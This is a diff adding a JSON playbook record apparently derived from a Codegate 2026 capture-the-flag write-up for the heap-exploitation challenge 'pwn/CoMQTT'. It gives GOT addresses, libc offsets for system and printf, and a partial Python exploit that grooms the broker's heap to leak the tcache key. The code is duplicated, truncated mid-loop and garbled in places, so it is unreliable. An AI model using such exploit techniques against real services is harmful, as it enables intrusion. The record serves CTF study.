@@ -1,0 +1,164 @@
+{
+  "id": "cloudtronusa-codegate2026-writeups-300a2026356a",
+  "technique_id": "TECH-25714A93A7AFC18E",
+  "name": "pwn/CoMQTT",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "heap_exploitation",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "This challenge ships a custom MQTT broker in extracted/deploy/mqtt, a deployment Dockerfile in extracted/Dockerfile, and the xinetd service config in extracted/xinetd.d/mqtt_server. The first important discovery is that the public port 33686 is not the MQTT broker itself. The xinetd config shows: server = /home/ctf/mqtt server_args = server port = 33686 So the challenge gives you a console of the MQTT server on 33686, and a random broker port that the MQTT clients must use is printed to that console. The solve must keep the admin connection open and also connect to the printed broker port. From the binary itself, the key fixed addresses are easy to extract: nm -n extracted/deploy/mqtt | rg 'b_retained|strlen|printf|puts' b_retained = 0x449f40 readelf -r extracted/deploy/mqtt | rg 'strlen|printf' strlen@GOT = 0x409050 printf@GOT = 0x409060 readelf -h extracted/deploy/mqtt the file type is",
+  "concept": "This challenge ships a custom MQTT broker in extracted/deploy/mqtt, a deployment Dockerfile in extracted/Dockerfile, and the xinetd service config in extracted/xinetd.d/mqtt_server. The first important discovery is that the public port 33686 is not the MQTT broker itself. The xinetd config shows: server = /home/ctf/mqtt server_args = server port = 33686 So the challenge gives you a console of the MQTT server on 33686, and a random broker port that the MQTT clients must use is printed to that console. The solve must keep the admin connection open and also connect to the printed broker port. From the binary itself, the key fixed addresses are easy to extract: nm -n extracted/deploy/mqtt | rg 'b_retained|strlen|printf|puts' b_retained = 0x449f40 readelf -r extracted/deploy/mqtt | rg 'strlen|printf' strlen@GOT = 0x409050 printf@GOT = 0x409060 readelf -h extracted/deploy/mqtt the file type is",
+  "objective": "Reproduce the documented solution for pwn/CoMQTT and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Final Solve",
+    "Final Solve (command 2)"
+  ],
+  "flag_method": {
+    "method": "The write-up states: flag is recovered",
+    "location": "solution text",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "CloudTronUSA/codegate2026-writeups",
+    "url": "https://github.com/CloudTronUSA/codegate2026-writeups/blob/03a808133c21b217d4b56d02616ff70ae5d966ab/pwn/comqtt.md",
+    "author": "CloudTronUSA",
+    "license": "not stated",
+    "path": "pwn/comqtt.md",
+    "commit": "03a808133c21b217d4b56d02616ff70ae5d966ab",
+    "retrieved_at": "2026-11-26T17:26:22.697826+00:00",
+    "content_sha256": "086221c3bb3fffe6a827f3ac90314676ec4e443ded371d70482675ba9beb7d80",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "b510891539200e35fe32b3f93ac169900dcbc76ff3be621eafc6fa6215d9e092",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 1,
+      "failed": 1,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 1,
+          "kind": "python",
+          "error": "python: SyntaxError: invalid syntax (<step-1>, line 53)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/CloudTronUSA/codegate2026-writeups/blob/03a808133c21b217d4b56d02616ff70ae5d966ab/pwn/comqtt.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/CloudTronUSA/codegate2026-writeups/blob/03a808133c21b217d4b56d02616ff70ae5d966ab/pwn/comqtt.md"
+  ],
+  "source_repository": "CloudTronUSA/codegate2026-writeups",
+  "author": "CloudTronUSA",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T17:26:22.697877+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "pwn/CoMQTT",
+      "heap_exploitation",
+      "Unknown"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "final-solve",
+      "phase": "exploitation",
+      "title": "Final Solve",
+      "action": "Run it like this:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import os\nimport re\nimport socket\nimport struct\nimport time\n\nHOST = os.environ.get(\"HOST\", \"{target_ip}\")\nADMIN_PORT = int(os.environ.get(\"ADMIN_PORT\", \"33686\"))\nATTEMPTS = int(os.environ.get(\"ATTEMPTS\", \"20\"))\n\nSTRLEN_GOT = 0x409050\nPRINTF_GOT = 0x409060\nPRINTF_OFF = 0x600F0\nSYSTEM_OFF = 0x58740\nRETAINED0_FIELDS = 0x44A040\n\nS = 0x10\nT = 0x30\n\nLIVE_SOCKETS: list[socket.socket] = []\n\ndef enc_varint(n: int) -> bytes:\n    out = bytearray()\n    while True:\n        b = n % 128\n        n //= 128\n        if n:\n            b |= 0x80\n        out.append(b)\n        if not n:\n            return bytes(out)\n\ndef read_varint(sock: socket.socket) -> int:\n    mul = 1\n    val = 0\n    while True:\n        c = sock.recv(1)\n        if not c:\n            raise EOFError(\"varint read failed\")\n        b = c[0]\n        val += (b & 0x7F) * mul\n        if not (b & 0x80):\n            return val\n        mul *= 128\n\ndef recv_pkt(sock: socket.socket) -> tuple[int, bytes]:\n    hdr = sock.recv(1)\n    if not hdr:\n        raise EOFError(\"packet read failed\")\n    typ = hdr[0]\n    rem = read_varint(sock)\n    data = bytearray()\n    while len(data)  bytes:\n    cid_b = cid.encode()\n    vh = b\"\\x00\\x04MQTT\\x04\\x02\\x00\\x3c\"\n    pl = struct.pack(\">H\", len(cid_b)) + cid_b\n    return b\"\\x10\" + enc_varint(len(vh) + len(pl)) + vh + pl\n\ndef publish_pkt(topic: str, payload: bytes, retain: bool = True) -> bytes:\n    topic_b = topic.encode()\n    body = struct.pack(\">H\", len(topic_b)) + topic_b + payload\n    return bytes([0x30 | (1 if retain else 0)]) + enc_varint(len(body)) + body\n\ndef subscribe_pkt(pid: int, topic: str) -> bytes:\n    topic_b = topic.encode()\n    body = struct.pack(\">H\", pid) + struct.pack(\">H\", len(topic_b)) + topic_b + b\"\\x00\"\n    return b\"\\x82\" + enc_varint(len(body)) + body\n\ndef close_quietly(sock: socket.socket | None) -> None:\n    if sock is None:\n        return\n    try:\n        sock.close()\n    except OSError:\n        pass\n\ndef close_live_sockets() -> None:\n    while LIVE_SOCKETS:\n        close_quietly(LIVE_SOCKETS.pop())\n\ndef parse_publish(data: bytes) -> tuple[str, bytes]:\n    tlen = struct.unpack(\">H\", data[:2])[0]\n    topic = data[2 : 2 + tlen].decode(errors=\"replace\")\n    payload = data[2 + tlen :]\n    return topic, payload\n\ndef mqtt_conn(host: str, port: int, name: str) -> socket.socket:\n    s = socket.create_connection((host, port), timeout=3.0)\n    s.settimeout(1.0)\n    s.sendall(connect_pkt(name))\n    typ, data = recv_pkt(s)\n    if typ != 0x20 or data != b\"\\x00\\x00\":\n        raise RuntimeError(f\"bad CONNACK: {typ:#x} {data!r}\")\n    return s\n\ndef mqtt_pub(sock: socket.socket, topic: str, payload: bytes) -> None:\n    sock.sendall(publish_pkt(topic, payload, True))\n    time.sleep(0.05)\n\nclass Admin:\n    def __init__(self, host: str, port: int):\n        self.sock = socket.create_connection((host, port), timeout=3.0)\n        self.sock.settimeout(0.2)\n        self.buf = \"\"\n\n    def close(self) -> None:\n        close_quietly(self.sock)\n\n    def _recv_some(self, deadline: float) -> str:\n        out = []\n        while time.time()  str:\n        return self._recv_some(time.time() + delay)\n\n    def read_banner(self) -> tuple[int, str]:\n        data = self._recv_some(time.time() + 2.0)\n        m = re.search(r\"Broker port : (\\d+)\", self.buf)\n        if not m:\n            raise RuntimeError(f\"failed to parse broker port from: {data!r}\")\n        return int(m.group(1)), self.buf\n\n    def cmd(self, line: str, delay: float = 0.8) -> str:\n        self.sock.sendall(line.encode() + b\"\\n\")\n        time.sleep(0.05)\n        return self.drain(delay)\n\ndef leak_tcache_key(\n    host: str, port: int, prefix: str\n) -> tuple[int, tuple[socket.socket, socket.socket, socket.socket], tuple[str, str, str]]:\n    a = mqtt_conn(host, port, prefix + \"A\")\n    b = mqtt_conn(host, port, prefix + \"B\")\n    c = mqtt_conn(host, port, prefix + \"C\")\n\n    ta = prefix + \"a\"\n    tb = prefix + \"b\"\n    tc = prefix + \"c\"\n    td = prefix + \"d\"\n    te = prefix + \"e\"\n\n    try:\n        for topic, payload in (\n            (ta, b\"A\" * S),\n            (tb, b\"B\" * S),\n            (tc, b\"C\" * S),\n        ):\n            mqtt_pub(a, topic, payload)\n        mqtt_pub(a, tb, b\"\")\n        mqtt_pub(a, td, b\"D\" * S)\n        mqtt_pub(a, ta, b\"\")\n        mqtt_pub(a, te, b\"E\" * S)\n\n        mqtt_pub(b, tc, b\"X\" * T)\n        b.sendall(subscribe_pkt(1, td))\n\n        deadline = time.time() + 2.0\n        while time.time() < deadline:",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-solve-command-2",
+      "phase": "exploitation",
+      "title": "Final Solve (command 2)",
+      "action": "Run it like this:",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 solve.py",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "final-solve",
+      "phase": "exploitation",
+      "title": "Final Solve",
+      "action": "Run it like this:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import os\nimport re\nimport socket\nimport struct\nimport time\n\nHOST = os.environ.get(\"HOST\", \"{target_ip}\")\nADMIN_PORT = int(os.environ.get(\"ADMIN_PORT\", \"33686\"))\nATTEMPTS = int(os.environ.get(\"ATTEMPTS\", \"20\"))\n\nSTRLEN_GOT = 0x409050\nPRINTF_GOT = 0x409060\nPRINTF_OFF = 0x600F0\nSYSTEM_OFF = 0x58740\nRETAINED0_FIELDS = 0x44A040\n\nS = 0x10\nT = 0x30\n\nLIVE_SOCKETS: list[socket.socket] = []\n\ndef enc_varint(n: int) -> bytes:\n    out = bytearray()\n    while True:\n        b = n % 128\n        n //= 128\n        if n:\n            b |= 0x80\n        out.append(b)\n        if not n:\n            return bytes(out)\n\ndef read_varint(sock: socket.socket) -> int:\n    mul = 1\n    val = 0\n    while True:\n        c = sock.recv(1)\n        if not c:\n            raise EOFError(\"varint read failed\")\n        b = c[0]\n        val += (b & 0x7F) * mul\n        if not (b & 0x80):\n            return val\n        mul *= 128\n\ndef recv_pkt(sock: socket.socket) -> tuple[int, bytes]:\n    hdr = sock.recv(1)\n    if not hdr:\n        raise EOFError(\"packet read failed\")\n    typ = hdr[0]\n    rem = read_varint(sock)\n    data = bytearray()\n    while len(data)  bytes:\n    cid_b = cid.encode()\n    vh = b\"\\x00\\x04MQTT\\x04\\x02\\x00\\x3c\"\n    pl = struct.pack(\">H\", len(cid_b)) + cid_b\n    return b\"\\x10\" + enc_varint(len(vh) + len(pl)) + vh + pl\n\ndef publish_pkt(topic: str, payload: bytes, retain: bool = True) -> bytes:\n    topic_b = topic.encode()\n    body = struct.pack(\">H\", len(topic_b)) + topic_b + payload\n    return bytes([0x30 | (1 if retain else 0)]) + enc_varint(len(body)) + body\n\ndef subscribe_pkt(pid: int, topic: str) -> bytes:\n    topic_b = topic.encode()\n    body = struct.pack(\">H\", pid) + struct.pack(\">H\", len(topic_b)) + topic_b + b\"\\x00\"\n    return b\"\\x82\" + enc_varint(len(body)) + body\n\ndef close_quietly(sock: socket.socket | None) -> None:\n    if sock is None:\n        return\n    try:\n        sock.close()\n    except OSError:\n        pass\n\ndef close_live_sockets() -> None:\n    while LIVE_SOCKETS:\n        close_quietly(LIVE_SOCKETS.pop())\n\ndef parse_publish(data: bytes) -> tuple[str, bytes]:\n    tlen = struct.unpack(\">H\", data[:2])[0]\n    topic = data[2 : 2 + tlen].decode(errors=\"replace\")\n    payload = data[2 + tlen :]\n    return topic, payload\n\ndef mqtt_conn(host: str, port: int, name: str) -> socket.socket:\n    s = socket.create_connection((host, port), timeout=3.0)\n    s.settimeout(1.0)\n    s.sendall(connect_pkt(name))\n    typ, data = recv_pkt(s)\n    if typ != 0x20 or data != b\"\\x00\\x00\":\n        raise RuntimeError(f\"bad CONNACK: {typ:#x} {data!r}\")\n    return s\n\ndef mqtt_pub(sock: socket.socket, topic: str, payload: bytes) -> None:\n    sock.sendall(publish_pkt(topic, payload, True))\n    time.sleep(0.05)\n\nclass Admin:\n    def __init__(self, host: str, port: int):\n        self.sock = socket.create_connection((host, port), timeout=3.0)\n        self.sock.settimeout(0.2)\n        self.buf = \"\"\n\n    def close(self) -> None:\n        close_quietly(self.sock)\n\n    def _recv_some(self, deadline: float) -> str:\n        out = []\n        while time.time()  str:\n        return self._recv_some(time.time() + delay)\n\n    def read_banner(self) -> tuple[int, str]:\n        data = self._recv_some(time.time() + 2.0)\n        m = re.search(r\"Broker port : (\\d+)\", self.buf)\n        if not m:\n            raise RuntimeError(f\"failed to parse broker port from: {data!r}\")\n        return int(m.group(1)), self.buf\n\n    def cmd(self, line: str, delay: float = 0.8) -> str:\n        self.sock.sendall(line.encode() + b\"\\n\")\n        time.sleep(0.05)\n        return self.drain(delay)\n\ndef leak_tcache_key(\n    host: str, port: int, prefix: str\n) -> tuple[int, tuple[socket.socket, socket.socket, socket.socket], tuple[str, str, str]]:\n    a = mqtt_conn(host, port, prefix + \"A\")\n    b = mqtt_conn(host, port, prefix + \"B\")\n    c = mqtt_conn(host, port, prefix + \"C\")\n\n    ta = prefix + \"a\"\n    tb = prefix + \"b\"\n    tc = prefix + \"c\"\n    td = prefix + \"d\"\n    te = prefix + \"e\"\n\n    try:\n        for topic, payload in (\n            (ta, b\"A\" * S),\n            (tb, b\"B\" * S),\n            (tc, b\"C\" * S),\n        ):\n            mqtt_pub(a, topic, payload)\n        mqtt_pub(a, tb, b\"\")\n        mqtt_pub(a, td, b\"D\" * S)\n        mqtt_pub(a, ta, b\"\")\n        mqtt_pub(a, te, b\"E\" * S)\n\n        mqtt_pub(b, tc, b\"X\" * T)\n        b.sendall(subscribe_pkt(1, td))\n\n        deadline = time.time() + 2.0\n        while time.time() < deadline:",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-solve-command-2",
+      "phase": "exploitation",
+      "title": "Final Solve (command 2)",
+      "action": "Run it like this:",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 solve.py",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T17:26:23.823295+00:00",
+  "updated_at": "2026-11-26T17:26:23.823313+00:00"
+}
